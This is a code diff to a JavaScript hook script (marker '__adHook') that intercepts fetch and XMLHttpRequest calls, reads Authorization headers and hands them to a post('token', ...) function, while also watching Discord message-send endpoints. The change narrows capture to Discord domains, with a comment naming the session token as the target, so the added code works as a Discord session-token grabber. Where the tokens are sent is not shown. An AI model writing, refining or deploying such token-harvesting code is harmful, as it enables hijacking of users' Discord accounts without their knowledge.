@@ -20,6 +20,8 @@
 
   const MARKER = '__adHook';
   const SEND_RE = /\/api\/v\d+\/channels\/[^/]+\/messages(?:\?|$)/i;
+  const DISCORD_RE = /^https?:\/\/(?:[a-z0-9-]+\.)?discord(?:app)?\.com\//i;
+  const isDiscordUrl = (url) => DISCORD_RE.test(String(url ?? ''));
 
   const post = (kind, payload) => {
     try {
@@ -46,8 +48,11 @@
       const url = typeof input === 'string' ? input : (input?.url ?? '');
       const method = String(init?.method ?? (isRequest(input) ? input.method : 'GET')).toUpperCase();
       try {
-        const auth = readAuth(init?.headers) ?? (isRequest(input) ? readAuth(input.headers) : null);
-        if (auth) post('token', { token: auth });
+        // only Discord's own requests carry the session token we care about
+        if (isDiscordUrl(url)) {
+          const auth = readAuth(init?.headers) ?? (isRequest(input) ? readAuth(input.headers) : null);
+          if (auth) post('token', { token: auth });
+        }
       } catch {}
       const promise = origFetch.apply(this, arguments);
       if (method === 'POST' && SEND_RE.test(url)) {
@@ -71,7 +76,9 @@
   };
 
   XMLHttpRequest.prototype.setRequestHeader = function (name, value) {
-    try { if (/^authorization$/i.test(String(name))) post('token', { token: String(value) }); } catch {}
+    try {
+      if (isDiscordUrl(this.__adU) && /^authorization$/i.test(String(name))) post('token', { token: String(value) });
+    } catch {}
     return xhrSet.apply(this, arguments);
   };
 
